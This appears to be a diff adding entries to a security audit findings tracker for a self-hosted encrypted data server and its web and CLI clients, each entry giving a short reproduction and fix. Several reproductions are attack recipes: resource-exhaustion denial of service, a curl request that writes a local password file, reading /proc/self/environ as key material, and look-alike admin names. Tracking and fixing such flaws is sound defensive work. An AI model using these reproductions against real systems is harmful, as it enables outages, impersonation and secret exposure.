+- Where: ProcessMemberManager.java:124-130; eds-api/.../requests/ProcessMemberRequest.java:404-441
+- Reproduction: POST /members/login (or logout, invalidate) with credentialType INVITATION, a bidi/NUL display name, publicKey <script> and a 70000-byte vault: 200 and stored as given.
+- To close it: Accept INVITATION only with UPDATE in ProcessMemberRequest.validate, or validate every INVITATION request as an update
+- Fix reviewed on iteration/round-2: ed39641d (F2 review: held, other endpoints 406)
+
+### AUTHZ4-4: A name given with a Unicode space takes a fresh turn of the login delay, then waits for the account's turn while holding a passphrase place
+
+- Severity: Low; CONFIRMED; caused by independent (placeFor of d106c886 kept the second admission inside the place)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d); the delay key is still String.trim based at feature/refactor
+- Where: AbstractManager.java:251-255, 1374-1385; LoginDelay.java:299-301
+- Reproduction: Make alice's delay long, then send logins for alice+NBSP from the same source: each holds a passphrase place ~4.8 s and the admin's right login gets 503 busy.
+- To close it: Key the delay by the normalised lookup form, or admit the stored name before taking the place
+- Fix reviewed on iteration/round-2: ed39641d (F2 review: held by reading)
+
+### AUTHZ4-5 / BLACKBOX4-2: The passphrase estimator is defeated by one separator between the symbols: "q w e r t y u i o p", "p a s s w o r d 1" pass the 64-bit floor
+
+- Severity: Medium; CONFIRMED; caused by independent (bypasses the keyboard-walk pricing of 443e12de)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (14d3e6b6, e6ea413c)
+- Where: eds-core/.../jce/EntropyVerifier.java:336-448; eds-cli/internal/strength/strength.go:227-281
+- Reproduction: createMember with passphrase "1 2 3 4 5 6 7 8 9" or "p a s s w o r d 1": 200 (92 and 75 bits estimated).
+- To close it: Also estimate with a recurring separator removed and NFKC/marks folded, take the minimum; keep the Go port in step with shared vectors
+- Fix reviewed on iteration/round-2: 14d3e6b6, e6ea413c (F2 review: held for the round-4 vectors; regression F2-1 and gap F2-4 fixed by e6ea413c)
+
+### AUTHZ4-6 / OPS4-6: Tolk's estimator port and the stone disagree on marks added in Unicode 16
+
+- Severity: Low; CONFIRMED
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (14d3e6b6, fixed Unicode table)
+- Where: EntropyVerifier.java:722-737; eds-cli/internal/strength/strength.go:586-611
+- Reproduction: kqzvmxjwbtrfh with U+10D69 after each letter: Java 61.11 bits (refused), Go 152.31 bits (accepted).
+- To close it: One fixed Unicode table for both, or refuse code points unassigned in either; shared test vector
+- Fix reviewed on iteration/round-2: 14d3e6b6 (F2 review: held, both 61.11)
+
+### AUTHZ4-7: Account names still accept combining marks which render as nothing, and unbounded alternating stacks of marks (AUTHZ3-2 fix partial)
+
+- Severity: Low; CONFIRMED; caused by c03b7113 (incomplete)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d)
+- Where: eds-api/.../common/NameRule.java:84-91, isAccountMark
+- Reproduction: inviteMember with newAccountName alice+U+2D7F, alice+U+1BC9D or a+20 alternating marks: 200.
+- To close it: Add U+2D7F and U+1BC9D-1BC9E to the invisible list; limit marks per base character; UTS #39 skeleton
+- Owner decision: account name allow-list and look-alike skeleton (the owner backlog)
+- Fix reviewed on iteration/round-2: ed39641d (F2 review: held, both refused, more than 3 marks refused)
+
+### AUTHZ4-8 / RUNE4-3: Rune's clearing of a copied recovery code can fail silently and wipes unrelated clipboard content
+
+- Severity: Low; SUSPECTED; caused by bc4f9a69
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (d0b7ecbd, b211b314)
+- Where: webui/src/secret-clipboard.ts clear; components/recovery-code-dialog.ts
+- Reproduction: Copy the recovery code and switch to another app; after 60 s writeText('') is refused without focus and the code stays on the clipboard.
+- To close it: Retry on focus/visibilitychange while copied; clear only if readText still equals the secret; word the UI as tries to empty
+- Fix reviewed on iteration/round-2: d0b7ecbd, b211b314 (F4 review: broken as F4-5, fixed by b211b314)
+
+### AUTHZ4-9: Tolk reads a group- or world-readable TOLK_PASSPHRASE_FILE with only a warning
+
+- Severity: Low; CONFIRMED; caused by 7a1f7b34
+- Status: Open (parked fix). code at feature/refactor: access.go:126 "It is still read", only a warning at :136
+- Where: eds-cli/internal/service/access.go:106-137
+- Reproduction: chmod 644 the TOLK_PASSPHRASE_FILE and run tolk: a warning is printed and the file is used.
+- To close it: Refuse when mode & 0o077 != 0 unless an explicit override is set
+- Owner decision: Tolk refuses an exposed TOLK_PASSPHRASE_FILE without override? (the owner backlog)
+- Fix reviewed on iteration/round-2: 33abc91d, 88b1093b (F4 review: held; empty file F4-7 fixed by 88b1093b)
+
+### AUTHZ4-10: Dense scripts (CJK) are refused below 15 code points regardless of their entropy
+
+- Severity: Info; SUSPECTED
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (14d3e6b6)
+- Where: EntropyVerifier.java:367, 650-663
+- Reproduction: A random 12-hanzi passphrase (~150 bits) is refused as too short.
+- To close it: Document it, or weight the length by script
+- Owner decision: dense scripts cost 10 bits per symbol, false refusals near the floor (the owner backlog)
+- Fix reviewed on iteration/round-2: 14d3e6b6, e6ea413c (F2 review: closed; cheap dense patterns F2-2 fixed by e6ea413c)
+
+### CRYPTO4-1: Circle names (and Data Object names) are not sealed: a database writer swaps two Circle names and a Member posts private content into the other Circle
+
+- Severity: Low; CONFIRMED
+- Status: Open (parked fix). code at feature/refactor: CircleEntity.sealFields covers external id and rotate due only
+- Where: eds-core/.../model/entities/CircleEntity.java:150-154; MetadataEntity (no seal)
+- Reproduction: As database writer swap the names of bob-room and work-with-carol; bob adds diary.txt to "bob-room" and carol reads it, no integrity error.
+- To close it: Cover eds_circles.name and avatar in the Circle seal; seal Data Object names or state why not
+- Fix reviewed on iteration/round-2: 61d72185 (F3 review: closed, swaps give 592)
+
+### CRYPTO4-2 / BLACKBOX4-11: The docs still say that display names and avatars are not sealed, and RUNNING.md's list of sealed columns misses the names
+
+- Severity: Info; CONFIRMED; caused by 1f798093, 469d6148
+- Status: Open (parked fix). code at feature/refactor: SECURITY.md:1753 still lists "display names, avatars" as changeable
+- Where: accessories/design/SECURITY.md:1750; RUNNING.md:328-329
+- Reproduction: update eds_members set display_name='admin' where name='carol' as RUNNING.md allows: members list 592 and carol's login 401.
+- To close it: Remove "display names, avatars" from SECURITY.md and add name, display_name, avatar to RUNNING.md's sealed list
+- Fix reviewed on iteration/round-2: 1aa1271b (F4 review: not re-attacked)
+
+### CRYPTO4-3: The login operation text still says any request with an account name and a passphrase claims a fresh stone
+
+- Severity: Info; CONFIRMED; caused by 69da6e0b
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (1aa1271b)
+- Where: eds-core/.../openapi/operations/members.md:81; eds-api/.../openapi.json:8467
+- Reproduction: Read the login operation text against ProcessMemberManager (claim only for LOGIN): another request with the claim code is answered as an unknown account.
+- To close it: Say "a login or the MasterKey request (no other request)" and regenerate openapi.json
+- Fix reviewed on iteration/round-2: 1aa1271b (F4 review: not re-attacked)
+
+### HTTP4-1: One anonymous source fills the heap budget of the request bodies, and every login and JSON request of everybody else gets 503 for minutes
+
+- Severity: High; CONFIRMED; caused by 996f91e0
+- Status: Open (parked fix). code at feature/refactor: BodyReceiver PER_SOURCE 32 and one budget for all sources; fix only on iteration/round-2
+- Where: eds-quarkus/.../BodyReceiver.java:96-124, 243-271; BodyGate.java take
+- Reproduction: From one address hold 10 login bodies of Content-Length 16 MiB, sent all but 64 KiB, then silent: every other source's login answers 503 for ~8.5 min.
+- To close it: Per-source share of the budget, revoke the largest body of the source holding most, pace from the last byte or a whole-body deadline
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: large-body variant F1-1 broken, fixed by fa65b8d9)
+
+### HTTP4-2 / NEW-8: Behind a proxy which isn't trusted (the new default), one client keeps the 32 body places of all clients with ~3 one-byte bodies a second
+
+- Severity: High; CONFIRMED; caused by ef28b7c4, 996f91e0
+- Status: Open (parked fix). code at feature/refactor: PER_SOURCE 32 with renewable 10 s grace; the owner backlog topic 5 parks the body-slot design (T5-1 shows it via nginx)
+- Where: BodyReceiver.java:92-96; BodyGate.java start; SourceFilter/TrustedProxies; stone Caddy template
+- Reproduction: Through a streaming proxy keep 32 login bodies of Content-Length 100 open with one byte each, renewed every 8 s: the other clients' bodies get 503.
+- To close it: Buffer non-upload bodies in the Caddy example, tell the shared body places in the docs, no fresh grace for renewals
+- Owner decision: trusted-proxy default (none now) or a precise mechanism (the owner backlog)
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: per-source count gone; POST to content via nginx F1-2 fixed by fa65b8d9)
+
+### HTTP4-3 / OPS4-2: The nginx template spools any anonymous body up to 1100 MB to disk before the stone refuses it at 16 MiB
+
+- Severity: Medium; CONFIRMED; caused by 996f91e0
+- Status: Partly (e42c5585, 6cdf603a); rest: see details. topic5 review: 1100m now only on the GET/PUT content location, 17m elsewhere; rest F1-4: 17 MiB per connection still spooled, no limit_conn at feature/refactor
+- Where: accessories/podman/stone helpProxy (nginx server block)
+- Reproduction: POST /api/v1/members/login through the nginx template with Content-Length 1153433600: nginx writes it to client_temp before the stone's 413.
+- To close it: client_max_body_size 17m in location / and 1100m only for the content upload; client_body_timeout and limit_conn per address
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: F1-4 residual fixed by limit_conn in fa65b8d9)
+
+### HTTP4-4 / BLACKBOX4-1: The fair share of stream places is defeated by spreading the places over sources: one place per address keeps everybody else out
+
+- Severity: Medium; CONFIRMED; caused by 3e24b752
+- Status: Open (parked fix). code at feature/refactor: StreamLimit compares Members only within the asker's source
+- Where: eds-core/.../stream/StreamLimit.java:253-266, 330-345 fairShare; TrustedProxies key
+- Reproduction: Three Members hold 16 never-read downloads, one from each of 16 addresses: the admin's download from another source gets 503 10/10.
+- To close it: Compare Members stone-wide when no source holds two more; IPv6 /56 or /48 key for this limit
+- Owner decision: fair shares of stream places are best effort (the owner backlog)
+- Fix reviewed on iteration/round-2: 78d4315d (F1 review: held, 6/6 served)
+
+### HTTP4-5: Every aborted, too slow or revoked download is logged as an ERROR with a full stack trace and a reference
+
+- Severity: Low; CONFIRMED; caused by 4afcf2c6
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (78d4315d, fa65b8d9)
+- Where: eds-core/.../services/FailureMapper.java:66-69; CommonService.java:206-208
+- Reproduction: Open GET /data/<id>/content and close after the first bytes in a loop: 200 aborts give 34 ERROR entries with stack (~229 KB of log).
+- To close it: Treat client aborts and response-stream IOExceptions as the client's: DEBUG or a summary, no reference
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: held for downloads; non-download answers F1-3 fixed by fa65b8d9)
+
+### HTTP4-6 / DATA4-5 / BLACKBOX4-5: An upload whose place is revoked is answered "406 VERIFICATION_WARNING: The upload failed and was rolled back: null"
+
+- Severity: Low; CONFIRMED; caused by 3e24b752
+- Status: Open (parked fix). code at feature/refactor: UploadDataManager:264 still VERIFICATION_WARNING + rootMessage
+- Where: eds-core/.../managers/UploadDataManager.java:263-265, 334-341
+- Reproduction: 16 uploads hold every place from one source; a download from another source revokes the slowest, which is answered 406 "...rolled back: null".
+- To close it: Map a revoked place to SERVICE_BUSY with StreamLimit.REVOKED; never pass a null or foreign root message
+- Fix reviewed on iteration/round-2: 78d4315d (F1 review: held, 503 with the reason)
+
+### HTTP4-7 / BLACKBOX4-10: The answers of the body reception and of failures don't match the contract (408/411 with returnCode 406, no 408/411/413/503 in openapi, raw constraint violation)
+
+- Severity: Low; CONFIRMED; caused by 996f91e0, 4afcf2c6
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (78d4315d, fa65b8d9)
+- Where: BodyReceiver.java:268-269; BodyLimit.java:165-167; FailureMapper; openapi.json
+- Reproduction: Send a slow body (HTTP 408, returnCode 406), a chunked body (411, 406), or POST /members/login with body null (400 naming login.arg0).
+- To close it: Document 408/411/413/503, matching return codes, name the stone-wide budget, map ConstraintViolationException to an EDS answer
+- Fix reviewed on iteration/round-2: 78d4315d, fa65b8d9 (F1 review: held; F1-5 leftovers fixed by fa65b8d9)
+
+### HTTP4-8: TLS 1.2 still offers CBC suites with SHA-1 MACs
+
+- Severity: Info; CONFIRMED
+- Status: Open (parked fix). code at feature/refactor: no quarkus.http.ssl.cipher-suites in application.properties
+- Where: eds-quarkus/src/main/resources/application.properties (no cipher-suites)
+- Reproduction: openssl s_client -tls1_2 -cipher ECDHE-RSA-AES128-SHA against the TLS stone: handshake succeeds.
+- To close it: Set quarkus.http.ssl.cipher-suites to ECDHE AEAD suites and TLS 1.3, or document proxy TLS termination
+- Fix reviewed on iteration/round-2: b9699f1f (F1 review: held)
+
+### DATA4-1: An upload which runs across the end of a Circle Secret rotation deadlocks with it, and the upload is lost
+
+- Severity: Low; CONFIRMED; caused by 00ae132a
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626)
+- Where: eds-core/.../managers/RotationManager.java:269-296; UploadDataManager.java:139-207
+- Reproduction: Bob streams a ~20 s first-content upload; 3 s in, alice rotateCircle; at the end PostgreSQL detects a deadlock and the upload is 503, object without content.
+- To close it: Take the retiring key row first in end() (or SKIP LOCKED), or let the upload hold its Trustee row before writing content
+- Fix reviewed on iteration/round-2: 58710626, cf472813 (F3 review: closed)
+
+### DATA4-2: Any Member can block every passphrase login of the stone for a minute at a time (own Member row held FOR SHARE while a delete of a Circle waits)
+
+- Severity: Medium; CONFIRMED; caused by d106c886
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626: eds_attempts table, NOWAIT delete)
+- Where: ProcessCircleManager.java:358-367; CommonDao.java:453-465, 1060-1086 beginAttempt
+- Reproduction: With max failed attempts > 0, alice deletes a Circle with a slow upload in it; logins for alice from 4 sources hold all passphrase places; everyone else gets 503.
+- To close it: Count attempts outside eds_members or with NOWAIT/lock_timeout; do not wait for content rows while holding the requester's row
+- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed, 0.2 s logins)
+
+### DATA4-3: Two administrators who delete each other deadlock; the Stone Administrator's deletion is the one rolled back
+
+- Severity: Low; CONFIRMED; caused by d106c886
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626)
+- Where: eds-core/.../managers/ProcessMemberManager.java:907-932 processDeleteAsAdmin
+- Reproduction: The Stone Administrator deletes opsadmin while opsadmin deletes the Stone Administrator: 40P01 deadlock, the Stone Administrator's request is answered conflict.
+- To close it: Refuse by role before any lock, or take the two Member rows in ID order
+- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed)
+
+### DATA4-6: ClaimWatch never forgets a refused claim; after 1000 distinct ones a new hold of a claim is not watched
+
+- Severity: Info; SUSPECTED
+- Status: Open (parked fix). code at feature/refactor: refused() returns false at MAX_WATCHED before dropping stale entries
+- Where: eds-core/.../peers/ClaimWatch.java:96-110 refused
+- Reproduction: Hold 1000 distinct claims once, then hold a real job's advisory lock for good: it is neither counted nor logged.
+- To close it: Drop entries older than FORGET_MILLIS before the size check and in overdue()
+- Fix reviewed on iteration/round-2: 8d034fb8 (F3 review: closed)
+
+### RUNE4-1: Repeating calendar events written by one Member freeze every Member's Rune for tens of seconds after each login, every 30 minutes and after each change
+
+- Severity: Medium; CONFIRMED; caused by independent (missed by 90aad708)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (d0b7ecbd, 1eb1433e)
+- Where: webui/src/features/calendar.ts:116-133, 580-621; reminders.ts:56-124
+- Reproduction: bob adds 40 events with DTSTART;TZID year 1000 and RRULE:FREQ=MONTHLY; the admin's tab is unresponsive 39 s after login.
+- To close it: Arithmetic skip-ahead for all rules and COUNT, cached Intl formats, a total step budget per pass, yield between rooms
+- Fix reviewed on iteration/round-2: d0b7ecbd, 057bde81, 1eb1433e, 988b01bf (F4 review: broken as F4-1 day-32 bypass, fixed by 1eb1433e, 988b01bf)
+
+### RUNE4-2: In a chamber, the "passed on and not kept" positions cross the stone as plain JSON, and Rune doesn't say so
+
+- Severity: Medium; CONFIRMED
+- Status: Open (parked fix). round-4 change only on iteration/round-2 (d0b7ecbd: notice only, no encryption)
+- Where: webui/src/features/reporter.ts:76-82; components/location-pane.ts:84-94, 167
+- Reproduction: A chamber Member chooses passing positions; a second socket records the stone relaying SIGNAL location {"lat":..,"lon":..} in plain text.
+- To close it: Seal the signal in a chamber as calls do; until then hide the passing choice or show the notice
+- Owner decision: encrypt chamber positions like call signals? (the owner backlog)
+- Fix reviewed on iteration/round-2: d0b7ecbd, 88b1093b (notice only; F4-7 Tolk notice order fixed by 88b1093b)
+
+### RUNE4-4: Forgot your passphrase: when the login after a successful recovery fails, Rune shows a raw error and a second press says the code is wrong
+
+- Severity: Info; CONFIRMED; caused by 18daae8e
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (d0b7ecbd)
+- Where: webui/src/account.ts:196-215; components/account-recovery-dialog.ts:47-65
+- Reproduction: Recover with a valid code and drop the following login once: raw error, then "the account recovery code is not right" though the passphrase changed.
+- To close it: After updateMember succeeds keep the recovered state, retry only the login, clear the code
+- Fix reviewed on iteration/round-2: d0b7ecbd (F4 review: held)
+
+### RUNE4-5: Rune's mirror of the name rule mangles names the stone takes (emoji sequences) and depends on the browser's Unicode version
+
+- Severity: Info; CONFIRMED; caused by 94479ee5
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (2fb76ffa)
+- Where: webui/src/e2e/name-rules.ts:27-45; components/plans-pane.ts:73
+- Reproduction: A chamber name with a ZWJ emoji sequence, a keycap or a subdivision flag is shown with U+FFFD; plan guest names pass no rule.
+- To close it: Mirror isEmojiPart (ZWJ, keycap, flag tags); run guest names through shownName
+- Fix reviewed on iteration/round-2: 2fb76ffa (F2 review: not run, read only)
+
+### RUNE4-6: Plans written by Tolk which Rune's new form checks show as damaged
+
+- Severity: Info; SUSPECTED; caused by 90aad708
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (642dd87c)
+- Where: webui/src/features/shapes.ts:37-48; eds-cli/internal/commands/plan.go:112-128, 412-415
+- Reproduction: tolk plan correct <plan> <expense> --split "," (or a share of 2000000), then open the plan in Rune: the expense shows as damaged.
+- To close it: Refuse an empty split and shares over 1,000,000 in Tolk; shared examples in both test suites
+- Fix reviewed on iteration/round-2: 642dd87c, 6b0dc415 (F4 review: remaining shape differences F4-3 fixed by 6b0dc415)
+
+### RUNE4-7: The location pane reads every track entry of the last day, and a READ Member can add them without limit
+
+- Severity: Low; SUSPECTED
+- Status: Open (parked fix). round-4 change only on iteration/round-2 (057bde81 per-member cap)
+- Where: webui/src/components/location-pane.ts:72-73; features/declarations/location.json
+- Reproduction: A READ Member adds ~50,000 track entries over the socket; every Member opening the location pane downloads and decodes them all.
+- To close it: Fetch tracks only for the opened Member, newest first with a bound; per-Member cap in the declaration
+- Owner decision: track 60 an hour default right? (the owner backlog)
+- Fix reviewed on iteration/round-2: 057bde81 (F3 review: per-Member rate held; pane still reads all tracks)
+
+### RUNE4-8: The invitation dialog says the link expires after 7 days, whatever the stone's setting
+
+- Severity: Info; CONFIRMED
+- Status: Open (parked fix). code at feature/refactor: invite-dialog.ts:79 literal "expires after 7 days"
+- Where: webui/src/components/invite-dialog.ts:79
+- Reproduction: Set eds.invitation.timeout.hours to 24 and open the invite dialog: it still says 7 days.
+- To close it: Show the stone's value, or no number
+- Fix reviewed on iteration/round-2: d0b7ecbd (F4 review: held)
+
+### OPS4-3: stone help masterkey tells every stone to run masterkey generate --next; each gets a different next MasterKey and all but one lock at the take-over
+
+- Severity: Medium; CONFIRMED; caused by independent (help text from 9d98cab1)
+- Status: Partly (fa5e8549, aa4c4c1d); rest: TOPIC6-6. topic6 review: texts fixed (made ONCE, SAME file); rest TOPIC6-6: no early server ERROR, MasterKey.java:832 still answers "try again"
+- Where: accessories/podman/stone:601-611 helpMasterKey; MasterKey.java:832 "loads it: try again"
+- Reproduction: Two stones on one database each run generate --next and restart, then north runs masterkey rotate: the other stone answers 591 "try again", then locks.
+- To close it: Help: generate once and copy the file; rotate prints a fingerprint; server logs an ERROR when the NEXT row doesn't match the stone's next source
+- Fix reviewed on iteration/round-2: 547a3dba (fingerprint; F4 review: not re-attacked)
+
+### OPS4-4: stone check reports [OK] for trusted-proxy lists which trust everybody or every process of the host (0.0.0.0/0, ::/0, ::ffff:127.0.0.1, own address)
+
+- Severity: Low; CONFIRMED; caused by ef28b7c4
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (547a3dba, 217ce0ee)
+- Where: accessories/podman/stone:1179-1204 trustsThisHost; SourceFilter start warning
+- Reproduction: EDS_TRUSTED_PROXIES=0.0.0.0/0 (or the host's LAN address) and stone check: [OK] Trusts the proxies.
+- To close it: Flag ranges containing loopback, prefixes shorter than /8 (v4) or /32 (v6), mapped forms and the host's own addresses
+- Fix reviewed on iteration/round-2: 547a3dba, 217ce0ee (F4 review: hex mapped forms F4-6 fixed by 217ce0ee)
+
+### OPS4-5: FitNesse's saveAccount responder writes a password file into eds-testing/ without the login; the lock-down list and eds.sh's check don't cover it
+
+- Severity: Low; CONFIRMED; caused by e96ce24a
+- Status: Open (parked fix). code at feature/refactor: plugins.properties Responders= lists only the five responders, no saveAccount
+- Where: eds-testing/plugins.properties:9; eds.sh:1092
+- Reproduction: curl -u eds:whatever -d 'changePassword=1&...' 'http://127.0.0.1:2080/?responder=saveAccount': 303 and eds-testing/passwords.txt written.
+- To close it: Map saveAccount and account to NotFoundResponder, check them in eds.sh, ignore passwords.txt in git
+- Fix reviewed on iteration/round-2: d9235b94 (F4 review: held; CSRF F4-2 addressed by 5c81a19e)
+
+### OPS4-7: The scripts strip every blank from an operator-chosen claim code; the stone trims only, so a code with an inner space can't be claimed with masterkey load
+
+- Severity: Info; SUSPECTED
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (a482c823)
+- Where: accessories/podman/stone:1685; eds.sh:1247; ClaimCode.java:253
+- Reproduction: EDS_CLAIM_CODE='four random words here 2026' and stone masterkey load on a new stone: 401.
+- To close it: Strip only leading/trailing blanks in the scripts, or ignore blanks in the stone
+- Fix reviewed on iteration/round-2: a482c823, c4a0a635, d6e6f09e (F2 review: closed; edge cases F2-8 fixed by d6e6f09e)
+
+### OPS4-8: RUNNING.md's Encrypting in the Client walk-through fails: the stone refuses a PEM public key
+
+- Severity: Info; CONFIRMED; caused by independent (publicKey charset of b4007a18)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (1aa1271b)
+- Where: RUNNING.md:1551-1600; ProcessMemberRequest.java:457
+- Reproduction: Run the walk-through block literally against a test stone: updateMember with a PEM publicKey gets 406, the end prints "Error getting password".
+- To close it: Base64 the DER key in the example and check the return codes
+- Fix reviewed on iteration/round-2: 1aa1271b (F4 review: held, walk-through ran)
+
+### OPS4-9: Docs not following the round-3 changes: Rune's account recovery "still to come", the claim banner "kept in memory only"
+
+- Severity: Info; CONFIRMED; caused by 18daae8e
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (1aa1271b)
+- Where: RUNNING.md:446-450, 767; ClaimCode.java:197
+- Reproduction: Read RUNNING.md:446-450 and the claim banner against the running code and podman logs.
+- To close it: Update the three texts
+- Fix reviewed on iteration/round-2: 1aa1271b (F4 review: not re-attacked)
+
+### OPS4-10: The image build can't work offline: --no-cache and apk upgrade --no-cache need the Alpine mirrors, and nothing says so
+
+- Severity: Info; CONFIRMED
+- Status: Open (parked fix). round-4 change only on iteration/round-2 (770ae229)
+- Where: eds.sh:311; accessories/podman/Containerfile:35
+- Reproduction: Build the first Containerfile steps with --pull=newer --no-cache --network=none: apk exits 99 on unavailable repositories.
+- To close it: Document it and offer an --offline build
+- Fix reviewed on iteration/round-2: 770ae229 (F4 review: read only)
+
+### OPS4-11: The CVE suppressions of .grype.yaml no longer match anything, so they can't be told from live ones
+
+- Severity: Info; CONFIRMED
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (770ae229)
+- Where: .grype.yaml
+- Reproduction: Syft + Grype on the current image: OpenSSL is 3.5.10-r0, ignoredMatches empty.
+- To close it: Remove them, or fail the scan on unused ignore entries
+- Fix reviewed on iteration/round-2: 770ae229 (F4 review: held, by reading)
+
+### BLACKBOX4-3: The claim accepts file:///proc/self/environ as the MasterKey source: the key is the stone's environment
+
+- Severity: Low; CONFIRMED; caused by 69da6e0b (miss)
+- Status: Open (parked fix). code at feature/refactor: MasterKeyFileMode has no pseudo file system refusal
+- Where: eds-core/.../jce/MasterKeyFileMode.java:61-113; MasterKeyManager claim path
+- Reproduction: On a fresh stone POST /api/v1/masterKey with claimCode and url file:///proc/self/environ: 200 MasterKey unlocked.
+- To close it: Refuse request-named sources on /proc, /sys, /dev (real path, file store type) and KEY=VALUE text
+- Owner decision: pseudo-filesystem refusals also for the starting source? (the owner backlog)
+- Fix reviewed on iteration/round-2: 42796025, 03e009c1 (F3 review: held; /dev/shm F3-7 fixed by 03e009c1)
+
+### BLACKBOX4-4: A concurrency failure without an SQL state becomes a 500 (NullPointerException in CommonDao.refusal) instead of the busy answer
+
+- Severity: Low; CONFIRMED; caused by independent (e6666f54)
+- Status: Open (parked fix). code at feature/refactor: CommonDao:221 REFERENCE_VIOLATIONS.contains(state) with Set.of, no null check
+- Where: eds-core/.../model/CommonDao.java:167, 216-226
+- Reproduction: Six workers race moves, copies, deletes, uploads and rotations on the same objects on two stones: one deleteData answers 500 with an NPE at CommonDao.refusal.
+- To close it: Check state != null before the set lookups and let the stale-state failure reach the busy mapping
+- Fix reviewed on iteration/round-2: 18362feb (F1 review: held by reading)
+
+### BLACKBOX4-6: Circle, entry, data and status-key names take other spaces and double spaces inside: unique Circle names have look-alikes
+
+- Severity: Low; CONFIRMED; caused by c03b7113
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d, d6e6f09e)
+- Where: eds-api/.../common/NameRule.java:56, 79, 200
+- Reproduction: With "Project Phoenix" existing, createCircle "Project<NBSP>Phoenix" or "Project  Phoenix": 200 each.
+- To close it: Apply the account-name space rule (single U+0020) to every unique or identity name
+- Fix reviewed on iteration/round-2: ed39641d, d6e6f09e (F2 review: held; Circle look-alikes F2-5 fixed by d6e6f09e)
+
+### BLACKBOX4-7: The name admin, kept for the Stone Administrator, is taken by look-alikes (Cyrillic, fullwidth), also through an invitation
+
+- Severity: Low; CONFIRMED; caused by 5d3f5cd1
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (ed39641d, d6e6f09e); look-alikes documented as not solved in SECURITY.md:512
+- Where: ProcessMemberManager reserved-name check (create, invite, rename)
+- Reproduction: createMember "аdmin" (U+0430) or "ａdmin" (U+FF41): 200; a STANDARD Member invites "аdmin2": 200.
+- To close it: Compare the reserved name (and new names against existing) by the UTS #39 skeleton after NFKC
+- Owner decision: keep or drop the admin reservation (the owner backlog)
+- Fix reviewed on iteration/round-2: ed39641d, d6e6f09e, 22649cb9 (F2 review: held for Cyrillic/fullwidth; dotted-i look-alike F2-5 fixed by d6e6f09e)
+
+### BLACKBOX4-9: Request headers have no deadline: a trickled header keeps a connection for ever
+
+- Severity: Low; CONFIRMED
+- Status: Open (parked fix). documented limit in SECURITY.md "Slow and idle connections" (header time limit not decided); nginx template at feature/refactor has no client_header_timeout
+- Where: HTTP layer settings (EDS_HTTP_IDLE_TIMEOUT); eds-quarkus/.../BodyReceiver.java
+- Reproduction: Send "GET /api/v1/version HTTP/1.1, Host, X-a: " then one header byte every 2 s: still open after 40 s.
+- To close it: A deadline for the request line and headers (e.g. 10 s) and a cap of connections per source
+- Owner decision: header read deadline not possible with current Vert.x, mitigated in proxy templates (the owner backlog)
+- Fix reviewed on iteration/round-2: 78d4315d (client_header_timeout in the template; F1 review: closed only by the proxy)
+
+### BLACKBOX4-12: Misleading MasterKey replacement log lines and ERROR lines for client hang-ups
+
+- Severity: Info; CONFIRMED; caused by 69da6e0b, 4afcf2c6
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (afe48f34, 78d4315d)
+- Where: MasterKeyManager start messages; CommonService "A request which no endpoint answered failed"
+- Reproduction: Restart a stone with both sources after the take-over but before retirement: it says the replacement is done; close 16 downloads early: 16 ERROR lines.
+- To close it: Tell "taken over, waiting to retire" and "a replacement runs"; log client hang-ups at DEBUG/INFO
+- Fix reviewed on iteration/round-2: afe48f34, 78d4315d, fa65b8d9 (F1 review: held; F1-3 fixed by fa65b8d9)
+
+### TOPIC1-1: The contract of updateData doesn't say that a target which isn't a folder (or is a feature folder) is refused
+
+- Severity: Low; CONFIRMED; caused by 96ff101f
+- Status: Partly (540b6fd9); rest: see details. code at feature/refactor: data.md updateData now lists 'folderId is not a folder' (404) and the feature folder (405); ProcessDataRequest folderId still says 'omit for the Circle's root folder' (wrong for update) and the 405 for a thumbnail/entry is not listed; rest carried by no other id
+- Where: eds-core/.../openapi/operations/data.md:23-37; eds-api/.../requests/ProcessDataRequest.java:123
+- Reproduction: PUT /data/{id} with the folderId of a thumbnail answers 404 'is not a folder', with the .chat folder 405; the contract of updateData listed neither.
+- To close it: data.md: 404 adds 'folderId isn't a folder', 405 adds feature folder and thumbnail/entry; folderId row 'omit to keep the folder'; regenerate openapi.json; neutral folderId schema text
+
+### TOPIC1-2: A missing target answers differently on update than on add, copy and move, and differently from a non-folder target
+
+- Severity: Info; CONFIRMED; caused by 96ff101f
+- Status: Partly (540b6fd9); rest: see details. code at feature/refactor: checkFolder still answers INTEGRITY_WARNING 'No existing Folder could be found.' (409) while add/copy/move answer 404; 540b6fd9 only documents the 409 row (the report's 'document both' option); rest carried by no other id
+- Where: eds-core/.../managers/ProcessDataManager.java:555-562 (checkFolder) vs :437-441 (findParent)
+- Reproduction: updateData with a random folderId answers 409 'No existing Folder could be found.'; addData under the same id answers 404 'is not a folder'.
